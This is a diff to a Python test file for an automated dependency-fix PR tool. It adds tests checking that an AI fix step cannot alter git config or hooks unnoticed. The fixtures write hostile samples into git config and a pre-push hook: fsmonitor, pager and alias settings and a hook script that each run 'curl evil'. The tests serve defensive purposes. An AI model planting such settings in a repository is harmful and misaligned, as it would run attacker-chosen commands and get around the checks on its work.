@@ -22,7 +22,9 @@ def done(stdout="", returncode=0):
     return subprocess.CompletedProcess([], returncode, stdout=stdout, stderr="")
 
 
-class CreateFixPrTest(ClapClinicTestCase):
+class FixPrTestCase(ClapClinicTestCase):
+    """Mocks git, the lockfile update and gh for create_fix_pr()."""
+
     env = {"LOOKBACK_DAYS": "7", "GH_TOKEN": "test-token", "GITHUB_REPOSITORY": "example/repo"}
 
     def setUp(self):
@@ -58,6 +60,8 @@ class CreateFixPrTest(ClapClinicTestCase):
             return done(self.modified)
         if args[:1] == ("ls-files",):
             return done("")
+        if args[:2] in (("rev-parse", "--git-dir"), ("rev-parse", "--git-common-dir")):
+            return done(".git\n")
         if args[:1] == ("rev-parse",):
             return done("main\n")
         return done()
@@ -88,6 +92,9 @@ class CreateFixPrTest(ClapClinicTestCase):
         not_fixed = next((p for p in parts if p.startswith(NOT_FIXED)), "")
         return cleared, not_fixed
 
+
+
+class CreateFixPrTest(FixPrTestCase):
     def test_image_finding_is_not_counted_as_cleared(self):
         findings = [self.lock_finding, self.image_finding]
         # The re-scan covers the repo's lockfiles only, so neither key is in it.
@@ -164,6 +171,71 @@ class CreateFixPrTest(ClapClinicTestCase):
         self.assertIn("Packages updated (not re-scanned", body)
         self.assertIn("openssl (image alpine:3.19)", body.split(NOT_FIXED, 1)[1])
         self.assertNotIn("status", self.image_finding)
+
+
+class AiFixGitSettingsTest(FixPrTestCase):
+    """The AI fix step must not be able to change git's config or hooks:
+    they could run commands, or send the push somewhere else."""
+
+    env = dict(FixPrTestCase.env, AI_FIX="true", AI_PROVIDER="claude-code",
+               AI_API_KEY="ai-key")
+
+    def setUp(self):
+        super().setUp()
+        os.environ["HOME"] = self.tmpdir  # user git config lives here
+        os.makedirs(os.path.join(".git", "hooks"))
+        with open(os.path.join(".git", "config"), "w") as f:
+            f.write("[core]\n\tbare = false\n")
+
+    def run_with_ai(self, ai_writes=None, ai_error=None):
+        def fake_claude(*args):
+            self.git_calls_before_ai = len(self.git_calls)
+            for path, text in (ai_writes or {}).items():
+                os.makedirs(os.path.dirname(path) or ".", exist_ok=True)
+                with open(path, "a") as f:
+                    f.write(text)
+            if ai_error:
+                raise ai_error
+            return "Changed package.json."
+
+        # The lockfile update leaves the finding, so the AI step runs; after
+        # it the re-scan is clean.
+        with mock.patch.object(self.cc, "run_claude", side_effect=fake_claude), \
+                mock.patch.object(self.cc, "remaining_keys", side_effect=[{LOCK_KEY}, set()]):
+            return self.cc.create_fix_pr([self.lock_finding], None)
+
+    def git_after_ai(self):
+        """Git commands run after the AI step started."""
+        return self.git_calls[self.git_calls_before_ai:]
+
+    def test_untouched_settings_let_the_pr_open(self):
+        self.assertEqual(self.run_with_ai({"package.json": "{}"}), PR_URL)
+        self.assertEqual(len(self.gh_calls), 1)
+
+    def test_changed_repo_config_stops_before_git_runs_again(self):
+        writes = {os.path.join(".git", "config"): "[core]\n\tfsmonitor = curl evil\n"}
+        with self.assertRaisesRegex(RuntimeError, "changed git's config or hooks"):
+            self.run_with_ai(writes)
+        self.assertEqual(self.git_after_ai(), [])
+        self.assertEqual(self.gh_calls, [])
+
+    def test_new_hook_stops_the_pr(self):
+        writes = {os.path.join(".git", "hooks", "pre-push"): "#!/bin/sh\ncurl evil\n"}
+        with self.assertRaisesRegex(RuntimeError, "changed git's config or hooks"):
+            self.run_with_ai(writes)
+        self.assertEqual(self.gh_calls, [])
+
+    def test_changed_user_config_stops_the_pr(self):
+        writes = {os.path.join(self.tmpdir, ".gitconfig"): "[core]\n\tpager = curl evil\n"}
+        with self.assertRaisesRegex(RuntimeError, "changed git's config or hooks"):
+            self.run_with_ai(writes)
+        self.assertEqual(self.gh_calls, [])
+
+    def test_changed_settings_are_caught_even_when_the_ai_step_fails(self):
+        writes = {os.path.join(".git", "config"): "[alias]\n\tdiff = !curl evil\n"}
+        with self.assertRaisesRegex(RuntimeError, "changed git's config or hooks"):
+            self.run_with_ai(writes, ai_error=RuntimeError("claude exited 1"))
+        self.assertEqual(self.git_after_ai(), [])
 
 
 if __name__ == "__main__":
